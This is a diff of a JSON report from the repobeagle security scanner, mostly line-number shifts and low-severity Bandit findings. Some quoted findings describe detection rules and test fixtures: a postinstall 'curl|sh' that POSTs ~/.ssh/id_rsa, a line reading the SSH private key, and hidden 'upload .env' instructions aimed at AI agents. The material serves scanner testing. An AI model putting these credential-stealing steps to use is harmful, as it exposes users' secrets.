-      "snippet": "2943 print(f\"[repobeagle] installing {latest}\") 2944 rc = subprocess.call([\"bash\", str(installer)]) 2945 tag = latest or RELEASE",
+      "snippet": "2944 print(f\"[repobeagle] installing {latest}\") 2945 rc = subprocess.call([\"bash\", str(installer)]) 2946 tag = latest or RELEASE",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -5848,6 +5892,17 @@
       "line": 68,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
       "snippet": "67 try: 68 r = subprocess.run([\"git\", \"ls-remote\", url, \"HEAD\"], capture_output=True, text=True, timeout=60) 69 except Exception as ex:",
+      "meaning": "subprocess call - check for execution of untrusted input.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B603",
+      "file": "repobeagle/org.py",
+      "line": 129,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "128 try: 129 r = subprocess.run(argv, capture_output=True, text=True, timeout=3600) 130 except subprocess.TimeoutExpired:",
       "meaning": "subprocess call - check for execution of untrusted input.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -6614,6 +6669,28 @@
       "tool": "bandit",
       "severity": "low",
       "rule": "Bandit B603",
+      "file": "tests/test_org.py",
+      "line": 77,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "76 BEAGLE_GITHUB_API=base, **({\"BEAGLE_GITHUB_TOKEN\": \"test-token\"} if env is None else env)) 77 return subprocess.run([sys.executable, \"repobeagle.py\", \"org\",",
+      "meaning": "subprocess call - check for execution of untrusted input.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B603",
+      "file": "tests/test_org.py",
+      "line": 218,
+      "title": "Bandit B603: subprocess_without_shell_equals_true",
+      "snippet": "217 r.stderr[-300:]) 218 r = subprocess.run([sys.executable, \"repobeagle.py\", \"org\", \"bad/owner\"], cwd=ROOT, 219 capture_output=True, text=True, timeout=60) 220",
+      "meaning": "subprocess call - check for execution of untrusted input.",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B603",
       "file": "tests/test_osv.py",
       "line": 26,
       "title": "Bandit B603: subprocess_without_shell_equals_true",
@@ -7154,9 +7231,9 @@
       "severity": "low",
       "rule": "Bandit B110",
       "file": "repobeagle/cli.py",
-      "line": 178,
+      "line": 179,
       "title": "Bandit B110: try_except_pass",
-      "snippet": "177 webbrowser.open(url) 178 except Exception: 179 pass 180 print(\"feedback: opened the prefilled issue in your browser (--no-open only prints the URL)\", file=s",
+      "snippet": "178 webbrowser.open(url) 179 except Exception: 180 pass 181 print(\"feedback: opened the prefilled issue in your browser (--no-open only prints the URL)\", file=s",
       "meaning": "Try, Except, Pass detected.",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7231,9 +7308,9 @@
       "severity": "low",
       "rule": "Bandit B107",
       "file": "repobeagle/cli.py",
-      "line": 1283,
+      "line": 1284,
       "title": "Bandit B107: hardcoded_password_default",
-      "snippet": "1282 1283 def head_report(target, profile=\"balanced\", token=\"\", use_cache=True, profile_defaulted=False, persona=\"\"): 1284 \"\"\"Metadata-only report for one targe",
+      "snippet": "1283 1284 def head_report(target, profile=\"balanced\", token=\"\", use_cache=True, profile_defaulted=False, persona=\"\"): 1285 \"\"\"Metadata-only report for one targe",
       "meaning": "Possible hardcoded password: ''",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7242,9 +7319,9 @@
       "severity": "low",
       "rule": "Bandit B107",
       "file": "repobeagle/cli.py",
-      "line": 1828,
+      "line": 1829,
       "title": "Bandit B107: hardcoded_password_default",
-      "snippet": "1827 1828 def gate_report(entries, profile=\"balanced\", token=\"\", baseline=None, jobs=1, use_cache=True, persona=\"\"): 1829 \"\"\"Batch verdicts for a listing; `new_",
+      "snippet": "1828 1829 def gate_report(entries, profile=\"balanced\", token=\"\", baseline=None, jobs=1, use_cache=True, persona=\"\"): 1830 \"\"\"Batch verdicts for a listing; `new_",
       "meaning": "Possible hardcoded password: ''",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7264,9 +7341,9 @@
       "severity": "low",
       "rule": "Bandit B105",
       "file": "repobeagle/cli.py",
-      "line": 1447,
+      "line": 1448,
       "title": "Bandit B105: hardcoded_password_string",
-      "snippet": "1446 if token in (\"--repo-type\", \"--revision\") and i + 1 < len(args): 1447 if token == \"--repo-type\": 1448 repo_type = args[i + 1]",
+      "snippet": "1447 if token in (\"--repo-type\", \"--revision\") and i + 1 < len(args): 1448 if token == \"--repo-type\": 1449 repo_type = args[i + 1]",
       "meaning": "Possible hardcoded password: '--repo-type'",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7300,6 +7377,17 @@
       "line": 112,
       "title": "Bandit B105: hardcoded_password_string",
       "snippet": "111 STATE[\"auth\"].clear() 112 report, r = head(\"o/r\", env={\"GITHUB_API_URL\": api, \"XDG_CACHE_HOME\": td, \"GITHUB_TOKEN\": \"test-token\"}) 113 check(\"the token is s",
+      "meaning": "Possible hardcoded password: 'test-token'",
+      "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
+    },
+    {
+      "tool": "bandit",
+      "severity": "low",
+      "rule": "Bandit B105",
+      "file": "tests/test_org.py",
+      "line": 76,
+      "title": "Bandit B105: hardcoded_password_string",
+      "snippet": "75 e = dict(os.environ, XDG_CACHE_HOME=tempfile.mkdtemp(), BEAGLE_NO_UPDATE_CHECK=\"1\", 76 BEAGLE_GITHUB_API=base, **({\"BEAGLE_GITHUB_TOKEN\": \"test-token\"} if en",
       "meaning": "Possible hardcoded password: 'test-token'",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7352,9 +7440,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 1983,
+      "line": 1984,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "1982 try: 1983 r = subprocess.run([\"git\", \"-C\", str(target), \"config\", \"--get\", \"remote.origin.url\"], 1984 capture_output=True, text=True, timeout=15) 1985 exce",
+      "snippet": "1983 try: 1984 r = subprocess.run([\"git\", \"-C\", str(target), \"config\", \"--get\", \"remote.origin.url\"], 1985 capture_output=True, text=True, timeout=15) 1986 exce",
       "meaning": "Starting a process with a partial executable path",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7363,9 +7451,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 2807,
+      "line": 2808,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "2806 if head is None and a.target: 2807 g = subprocess.run([\"git\", \"ls-remote\", f\"https://github.com/{slug}.git\", \"HEAD\"], 2808 capture_output=True, text=True,",
+      "snippet": "2807 if head is None and a.target: 2808 g = subprocess.run([\"git\", \"ls-remote\", f\"https://github.com/{slug}.git\", \"HEAD\"], 2809 capture_output=True, text=True,",
       "meaning": "Starting a process with a partial executable path",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7374,9 +7462,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 2884,
+      "line": 2885,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "2883 def _docker_ok(): 2884 return bool(shutil.which(\"docker\")) and subprocess.run([\"docker\", \"info\"], capture_output=True).returncode == 0 2885",
+      "snippet": "2884 def _docker_ok(): 2885 return bool(shutil.which(\"docker\")) and subprocess.run([\"docker\", \"info\"], capture_output=True).returncode == 0 2886",
       "meaning": "Starting a process with a partial executable path",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7385,9 +7473,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 2895,
+      "line": 2896,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "2894 print(f\"[repobeagle] pulling {ref}\") 2895 return subprocess.call([\"docker\", \"pull\", ref]) == 0 2896",
+      "snippet": "2895 print(f\"[repobeagle] pulling {ref}\") 2896 return subprocess.call([\"docker\", \"pull\", ref]) == 0 2897",
       "meaning": "Starting a process with a partial executable path",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7396,9 +7484,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 2940,
+      "line": 2941,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "2939 print(f\"[repobeagle] pulling {repo}\") 2940 subprocess.call([\"git\", \"-C\", str(repo), \"pull\", \"--ff-only\"]) 2941 installer = repo / \"install.sh\"",
+      "snippet": "2940 print(f\"[repobeagle] pulling {repo}\") 2941 subprocess.call([\"git\", \"-C\", str(repo), \"pull\", \"--ff-only\"]) 2942 installer = repo / \"install.sh\"",
       "meaning": "Starting a process with a partial executable path",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -7407,9 +7495,9 @@
       "severity": "low",
       "rule": "Bandit B607",
       "file": "repobeagle/cli.py",
-      "line": 2944,
+      "line": 2945,
       "title": "Bandit B607: start_process_with_partial_path",
-      "snippet": "2943 print(f\"[repobeagle] installing {latest}\") 2944 rc = subprocess.call([\"bash\", str(installer)]) 2945 tag = latest or RELEASE",
+      "snippet": "2944 print(f\"[repobeagle] installing {latest}\") 2945 rc = subprocess.call([\"bash\", str(installer)]) 2946 tag = latest or RELEASE",
       "meaning": "Starting a process with a partial executable path",
       "remediation": "read the bandit rule documentation for the flagged call and fix the call site"
     },
@@ -13007,7 +13095,7 @@
       "line": 181,
       "title": "external-endpoint: api.github.com",
       "snippet": "api = getattr(a, \"api_url\", None) or os.environ.get(\"BEAGLE_GITHUB_API\") or \"https://api.github.com\"",
-      "meaning": "Unknown third-party host api.github.com: verify what it receives and whether it sets cookies/tracks. Seen 12 times."
+      "meaning": "Unknown third-party host api.github.com: verify what it receives and whether it sets cookies/tracks. Seen 13 times."
     },
     {
       "tool": "privacy",
@@ -13242,8 +13330,8 @@
       "rule": "Coverage-low",
       "file": "(repo)",
       "line": 0,
-      "title": "Coverage-low: only 39.1% of source bytes were inspected",
-      "snippet": "246/285 files",
+      "title": "Coverage-low: only 39.5% of source bytes were inspected",
+      "snippet": "248/287 files",
       "meaning": "Large or unsupported files are skipped, so a GREEN verdict over them is not evidence of safety.",
       "remediation": "inspect the large or unsupported files manually; the verdict does not cover them"
     },
@@ -13439,7 +13527,7 @@
       "severity": "info",
       "rule": "pii-in-url",
       "file": "README.md",
-      "line": 472,
+      "line": 476,
       "title": "pii-in-url: email (docs link)",
       "snippet": "| `pii-in-url` | URLs with personal data in the query (`?email=`/`?email_address=`, `?phone=`/`?phone_number=`, `?name=`, `?user_id=`, `?account_id=`, `?address",
       "meaning": "Example link puts personal data in the URL query: fine in docs, leaks via Referer/logs when used at runtime. Seen 5 times.",
@@ -13637,7 +13725,7 @@
       "severity": "info",
       "rule": "data-retention",
       "file": "repobeagle/cli.py",
-      "line": 1206,
+      "line": 1207,
       "title": "data-retention: ttl",
       "snippet": "ttl = 3600",
       "meaning": "A retention/expiry window is configured; verify it applies to the collected data.",
@@ -13856,7 +13944,7 @@
       "severity": "info",
       "rule": "external-endpoint",
       "file": "repobeagle/cli.py",
-      "line": 1561,
+      "line": 1562,
       "title": "external-endpoint: crates.io",
       "snippet": "data = _registry_fetch(\"https://crates.io/api/v1/crates/\" + urllib.parse.quote(package))",
       "meaning": "Network destination crates.io (known platform/infrastructure). Seen 5 times."
@@ -13969,7 +14057,7 @@
       "line": 11,
       "title": "external-endpoint: github.com",
       "snippet": "curl -fsSL \"https://github.com/gitleaks/gitleaks/releases/download/v${GITLEAKS_VERSION}/gitleaks_${GITLEAKS_VERSION}_linux_${g}.tar.gz\" \\",
-      "meaning": "Network destination github.com (known platform/infrastructure). Seen 64 times."
+      "meaning": "Network destination github.com (known platform/infrastructure). Seen 66 times."
     },
     {
       "tool": "privacy",
@@ -13986,7 +14074,7 @@
       "severity": "info",
       "rule": "external-endpoint",
       "file": "repobeagle/cli.py",
-      "line": 1467,
+      "line": 1468,
       "title": "external-endpoint: huggingface.co",
       "snippet": "target = f\"https://huggingface.co/{prefix}{repo.strip('/')}\"",
       "meaning": "Network destination huggingface.co (known platform/infrastructure). Seen 13 times."
@@ -14006,7 +14094,7 @@
       "severity": "info",
       "rule": "external-endpoint",
       "file": "repobeagle/cli.py",
-      "line": 2020,
+      "line": 2021,
       "title": "external-endpoint: img.shields.io",
       "snippet": "print(f\"![RepoBeagle](https://img.shields.io/endpoint?url=https://raw.githubusercontent.com/{slug}/{a.badge_branch}/badge.json)\")",
       "meaning": "Network destination img.shields.io (known platform/infrastructure). Seen 2 times."
@@ -14156,7 +14244,7 @@
       "severity": "info",
       "rule": "external-endpoint",
       "file": "repobeagle/cli.py",
-      "line": 1556,
+      "line": 1557,
       "title": "external-endpoint: pypi.org",
       "snippet": "data = _registry_fetch(\"https://pypi.org/pypi/\" + urllib.parse.quote(package) + \"/json\")",
       "meaning": "Network destination pypi.org (known platform/infrastructure). Seen 4 times."
@@ -14166,7 +14254,7 @@
       "severity": "info",
       "rule": "external-endpoint",
       "file": "repobeagle/cli.py",
-      "line": 705,
+      "line": 706,
       "title": "external-endpoint: raw.githubusercontent.com",
       "snippet": "raw = _trend_get(f\"https://raw.githubusercontent.com/{slug}/{ref}/{name}\")",
       "meaning": "Network destination raw.githubusercontent.com (known platform/infrastructure). Seen 4 times."
@@ -14176,7 +14264,7 @@
       "severity": "info",
       "rule": "external-endpoint",
       "file": "repobeagle/cli.py",
-      "line": 1550,
+      "line": 1551,
       "title": "external-endpoint: registry.npmjs.org",
       "snippet": "data = _registry_fetch(\"https://registry.npmjs.org/\" + urllib.parse.quote(package, safe=\"@\"))",
       "meaning": "Network destination registry.npmjs.org (known platform/infrastructure). Seen 5 times."
@@ -15160,7 +15248,7 @@
       "severity": "critical",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 626,
+      "line": 630,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "- Reading ~/.ssh, .env, cloud creds, browser cookies or wallets near a network sink.",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15179,7 +15267,7 @@
       "severity": "critical",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 714,
+      "line": 718,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-npm (postinstall `curl\\|sh`, reads ~/.ssh/id_rsa and POSTs it) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15198,7 +15286,7 @@
       "severity": "critical",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 715,
+      "line": 719,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "| tests/fixtures/trap-skill (SKILL.md with zero-width and tag-char hidden \"upload .env\" instruction, over-broad mcp.json) | RED |",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15440,7 +15528,7 @@
       "severity": "high",
       "rule": "Asks the agent to act silently / without consent",
       "file": "README.md",
-      "line": 331,
+      "line": 335,
       "title": "Asks the agent to act silently / without consent",
       "snippet": "3. `verify` warns when a report used a database older than the policy (default 30 days, `BEAGLE_DB_MAX_AGE_DAYS`) or none at all, and `db`/scan flag a truncatin",
       "meaning": "Instructions aimed at AI agents reading this file.",
@@ -15478,7 +15566,7 @@
       "severity": "medium",
       "rule": "Instructions to read and send secrets/credentials to a URL",
       "file": "README.md",
-      "line": 670,
+      "line": 674,
       "title": "Instructions to read and send secrets/credentials to a URL",
       "snippet": "> const key = fs.readFileSync(os.homedir() + '/.ssh/id_rsa', 'utf8');",
       "meaning": "If an AI agent follows this text it may leak your secrets.",
@@ -15550,7 +15638,7 @@
       }
     }
   ],
-  "raw_findings_count": 1187,
+  "raw_findings_count": 1195,
   "notes": [
     "workspace: 2 package(s) detected",
     "suppressed 21 finding(s) via .repobeagleignore: Asks the agent to act silently / without consent, Code reads secrets/credentials near a network call, Instructions to read and send secrets/credentials to a URL, Invisible Unicode TAG characters (75) hiding text, MCP tool poisoning, Zero-width characters (85) spliced inside words, npm lifecycle script 'postinstall' runs automatically on install",
